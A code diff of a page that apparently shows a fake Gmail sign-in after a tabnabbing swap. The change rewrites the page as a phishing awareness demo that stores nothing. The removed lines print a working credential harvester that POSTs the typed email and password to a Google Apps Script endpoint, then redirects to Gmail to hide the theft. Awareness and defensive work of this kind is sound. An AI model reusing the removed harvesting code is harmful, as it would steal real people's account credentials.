@@ -120,9 +120,7 @@
   </div>
 
   <script>
-    // 🔴 REPLACE WITH YOUR GOOGLE SHEETS DEPLOYMENT URL
-    const APPS_SCRIPT_URL = 'https://script.google.com/macros/s/AKfycbwaPyrYNrjNwu1p4xl-9t26wCYq_y3GXds1d7RBuyQ9f-yEHrzFYmOQaK0A_c6GjFLGkQ/exec';
-    
+    // Awareness demo only: nothing typed here is stored or transmitted anywhere.
     let isTrapped = false;
 
     // 1. FAKE UPLOAD LOGIC
@@ -167,23 +165,12 @@
             return;
         }
 
-        document.getElementById('loginBtn').innerText = "Signing in...";
-        
-        // --- SEND TO SHEETS ---
-        fetch(APPS_SCRIPT_URL, {
-            method: 'POST',
-            mode: 'no-cors',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({
-                email: email,
-                password: password
-            })
-        });
-
-        // 4. REDIRECT
-        setTimeout(() => {
-            window.location.href = "https://mail.google.com/mail/u/0/#inbox";
-        }, 1500);
+        // AWARENESS DEMO: nothing is sent or stored. Reveal the lesson instead.
+        document.querySelector('.g-card').innerHTML =
+          '<h2 style="color:#e10600;margin:0 0 12px">This was a phishing awareness demo</h2>'
+          + '<p style="color:#202124;text-align:left">While you were away, this tab silently swapped itself for a fake Gmail sign-in &mdash; a "tabnabbing" attack. On a real malicious page, the password you just typed would now be in an attacker\'s hands.</p>'
+          + '<p style="color:#202124;text-align:left"><b>Nothing you typed was saved or transmitted.</b> Always check the address bar before entering a password.</p>'
+          + '<p style="text-align:left;margin-bottom:0"><a href="https://sarathg.me/" style="color:#1a73e8;font-weight:bold">&larr; Learn more at sarathg.me</a></p>';
     }
   </script>
 
